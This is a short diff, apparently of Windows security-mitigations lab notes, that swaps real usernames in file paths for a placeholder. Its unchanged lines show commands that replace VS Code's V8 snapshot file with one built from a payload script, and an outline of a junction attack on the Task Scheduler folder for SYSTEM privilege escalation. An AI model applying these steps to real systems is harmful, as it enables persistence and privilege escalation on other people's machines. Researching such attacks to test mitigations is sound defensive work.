@@ -9958,8 +9958,8 @@ npm install -g electron-mksnapshot@39.3.0
 npx electron-mksnapshot "c:\Windows_Mitigations_Lab\v8_snapshot_payload.js"
 
 # Get-Process *code* | Stop-Process -Force
-copy "C:\Users\dev\AppData\Local\Programs\Microsoft VS Code\591199df40\v8_context_snapshot.bin" "C:\Users\dev\AppData\Local\Programs\Microsoft VS Code\591199df40\v8_context_snapshot.bin.bak"
-copy /y v8_context_snapshot.bin "C:\Users\dev\AppData\Local\Programs\Microsoft VS Code\591199df40\v8_context_snapshot.bin"
+copy "C:\Users\<USER>\AppData\Local\Programs\Microsoft VS Code\591199df40\v8_context_snapshot.bin" "C:\Users\<USER>\AppData\Local\Programs\Microsoft VS Code\591199df40\v8_context_snapshot.bin.bak"
+copy /y v8_context_snapshot.bin "C:\Users\<USER>\AppData\Local\Programs\Microsoft VS Code\591199df40\v8_context_snapshot.bin"
 
 # Launch VS Code
 "%LOCALAPPDATA%\Programs\Microsoft VS Code\Code.exe"
@@ -13725,7 +13725,7 @@ Attack flow (the pattern Redirection Guard kills):
 
 Task Scheduler writes to: C:\Windows\System32\Tasks\
 Attack vector:
-1. Create junction: C:\Users\Public\EvilTasks -> C:\Windows\System32\Tasks
+1. Create junction: C:\Users\<USER>\EvilTasks -> C:\Windows\System32\Tasks
 2. Trigger Task Scheduler to write through our junction
 3. If successful, we can plant malicious scheduled tasks
 4. Tasks run as SYSTEM -> full privilege escalation
